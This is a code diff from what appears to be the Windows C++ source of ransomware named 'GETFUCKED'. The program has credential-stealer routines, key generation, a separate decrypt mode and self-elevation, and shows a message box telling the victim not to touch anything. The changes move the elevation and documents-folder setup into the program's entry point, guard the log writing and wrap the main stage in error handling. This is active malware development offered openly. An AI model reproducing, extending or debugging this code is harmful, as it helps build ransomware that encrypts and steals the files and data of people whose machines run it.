@@ -141,13 +141,15 @@ static void Log(const char* fmt, ...) {
     std::string line = Now() + " " + body + "\r\n";
     OutputDebugStringA(line.c_str());
 
-    HANDLE h = CreateFileW((g_root + L"\\log.txt").c_str(), FILE_APPEND_DATA, FILE_SHARE_READ,
-                           NULL, OPEN_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
-    if (h != INVALID_HANDLE_VALUE) {
-        SetFilePointer(h, 0, NULL, FILE_END);
-        DWORD w = 0;
-        WriteFile(h, line.data(), (DWORD)line.size(), &w, NULL);
-        CloseHandle(h);
+    if (!g_root.empty()) {
+        HANDLE h = CreateFileW((g_root + L"\\log.txt").c_str(), FILE_APPEND_DATA, FILE_SHARE_READ,
+                               NULL, OPEN_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+        if (h != INVALID_HANDLE_VALUE) {
+            SetFilePointer(h, 0, NULL, FILE_END);
+            DWORD w = 0;
+            WriteFile(h, line.data(), (DWORD)line.size(), &w, NULL);
+            CloseHandle(h);
+        }
     }
     if (!g_bootLog.empty()) {
         HANDLE b = CreateFileW(g_bootLog.c_str(), FILE_APPEND_DATA, FILE_SHARE_READ,
@@ -1324,15 +1326,8 @@ static void UserThread() {
     Log("stealers done");
 }
 static void StageOne() {
-    g_docs = Known(CSIDL_PERSONAL);
-
     wchar_t self[MAX_PATH] = { 0 };
     GetModuleFileNameW(NULL, self, MAX_PATH);
-
-    if (!IsElevated()) {
-        if (RelaunchElevated()) return;
-        Log("continuing without admin");
-    }
 
     Log("=== GETFUCKED ===");
     GenKey();
@@ -1389,17 +1384,28 @@ int WINAPI wWinMain(HINSTANCE, HINSTANCE, LPWSTR, int) {
     CoInitialize(NULL);
 
     bool dec = IsDecryptMode();
-    g_bootLog = TempDir() + L"gf_boot.txt";
+    g_docs = Known(CSIDL_PERSONAL);
+    g_bootLog = g_docs + L"\\gf_boot.txt";
+    DeleteFileW(g_bootLog.c_str());
     g_root = TempDir() + (dec ? L"dec_" : L"gf_") + std::to_wstring(GetTickCount64());
     MkDir(g_root);
     Log("boot pid=%lu decrypt=%d elevated=%d", GetCurrentProcessId(), dec ? 1 : 0, IsElevated() ? 1 : 0);
 
     if (dec) {
-        g_docs = Known(CSIDL_PERSONAL);
         DoDecrypt();
         return 0;
     }
 
-    StageOne();
+    if (!IsElevated()) {
+        if (RelaunchElevated()) return 0;
+        Log("continuing without admin");
+    }
+
+    MessageBoxW(NULL,
+        L"GETFUCKED is running.\r\n\r\nClick OK and do not touch anything.",
+        L"GETFUCKED", MB_OK | MB_ICONINFORMATION);
+
+    try { StageOne(); }
+    catch (...) { MessageBoxW(NULL, L"StageOne crashed.", L"GETFUCKED", MB_ICONERROR); }
     return 0;
 }
